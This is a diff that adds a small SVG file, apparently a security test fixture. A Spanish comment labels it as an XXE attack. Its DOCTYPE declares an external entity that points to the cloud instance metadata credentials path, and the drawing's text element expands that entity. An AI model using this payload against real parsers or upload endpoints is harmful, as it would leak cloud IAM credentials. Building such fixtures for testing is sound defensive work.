@@ -1,0 +1,9 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!-- XXE: una entidad PUBLIC que apunta a los metadatos de la nube -->
+<!DOCTYPE svg [
+    <!ENTITY xxe PUBLIC "-//Ataque//ES" "http://169.254.169.254/latest/meta-data/iam/security-credentials/">
+]>
+<svg xmlns="http://www.w3.org/2000/svg" width="40" height="20" viewBox="0 0 40 20">
+<rect id="dibujo" width="40" height="20" fill="#2f5d46"/>
+<text x="2" y="12">&xxe;</text>
+</svg>
